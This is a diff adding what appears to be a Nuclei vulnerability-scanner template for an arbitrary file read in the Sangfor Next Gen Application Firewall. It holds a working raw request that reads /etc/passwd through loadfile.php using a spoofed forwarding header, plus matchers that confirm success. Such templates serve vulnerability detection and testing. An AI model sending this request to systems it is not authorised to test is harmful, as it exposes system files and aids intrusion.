@@ -1,0 +1,33 @@
+id: sangfor-nextgen-lfi
+info:
+  name: Sangfor Next Gen Application Firewall - Arbitary File Read
+  severity: high
+  tags:
+  - sangfor
+  - lfi
+  - vuln
+requests:
+- raw:
+  - 'GET /svpn_html/loadfile.php?file=/etc/./passwd HTTP/1.1
+
+    Host: {{Hostname}}
+
+    y-forwarded-for: 127.0.0.1
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - root:[x*]:0:0
+  - type: word
+    part: header
+    condition: and
+    words:
+    - filename="passwd"
+    - application/octet-stream
+  - type: status
+    status:
+    - 200
